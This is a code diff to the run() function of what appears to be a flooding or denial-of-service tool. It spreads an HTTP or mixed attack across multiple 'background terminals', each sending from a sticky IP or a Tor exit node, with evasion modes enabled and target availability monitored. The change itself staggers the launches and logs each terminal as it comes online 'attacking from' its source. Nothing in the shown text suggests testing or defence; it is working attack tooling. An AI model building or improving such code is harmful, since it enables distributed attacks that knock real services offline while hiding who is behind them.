@@ -839,11 +839,12 @@ def run(jid, job, tasks, params):
     if extras:
         tasks.log(jid, "[*] Evasion modes: " + ", ".join(extras) + "\n")
     if len(terminals) > 1:
-        tasks.log(jid, f"[*] Launching {len(terminals)} background terminals; each runs "
-                       f"the {atk.upper()} attack as a separate source.\n")
-        for t in terminals:
-            src = t.get("sticky_ip") or (t.get("proxy") and "Tor exit node") or "default source"
-            tasks.log(jid, f"    {t['term_label']}: source = {src}\n")
+        tasks.log(jid, f"[*] Launching {len(terminals)} background terminals one by one "
+                       f"({atk.upper()} on separate sources). Watch them come online "
+                       "below as the flood starts.\n")
+    else:
+        src = terminals[0].get("sticky_ip") or (terminals[0].get("proxy") and "Tor exit node") or "default source"
+        tasks.log(jid, f"[*] Source: {src}\n")
     tasks.log(jid, "[*] Monitoring target availability...\n")
 
     stop = threading.Event()
@@ -852,7 +853,7 @@ def run(jid, job, tasks, params):
     mon.start()
     started = time.time()
 
-    def start_engines(t):
+    def start_engines(t, progress=None):
         engs = []
         if atk in ("http", "mixed"):
             use_fast = t.get("engine") == "fast" or (
@@ -889,14 +890,23 @@ def run(jid, job, tasks, params):
         threads = [threading.Thread(target=fn, daemon=True) for fn in engs]
         for x in threads:
             x.start()
+        if progress is not None:
+            with _l:
+                progress["active"] += 1
+                n = progress["active"]
+            src = t.get("sticky_ip") or (t.get("proxy") and "Tor exit node") or "default source"
+            tasks.log(jid, f"    [OK] {t['term_label']} online ({n}/{progress['total']}) "
+                           f"- attacking from {src}\n")
         for x in threads:
             x.join()
 
     term_threads = []
+    progress = {"active": 0, "total": len(terminals)}
     for t in terminals:
-        th = threading.Thread(target=start_engines, args=(t,), daemon=True)
+        th = threading.Thread(target=start_engines, args=(t, progress), daemon=True)
         th.start()
         term_threads.append(th)
+        time.sleep(0.12)
     for th in term_threads:
         th.join()
 
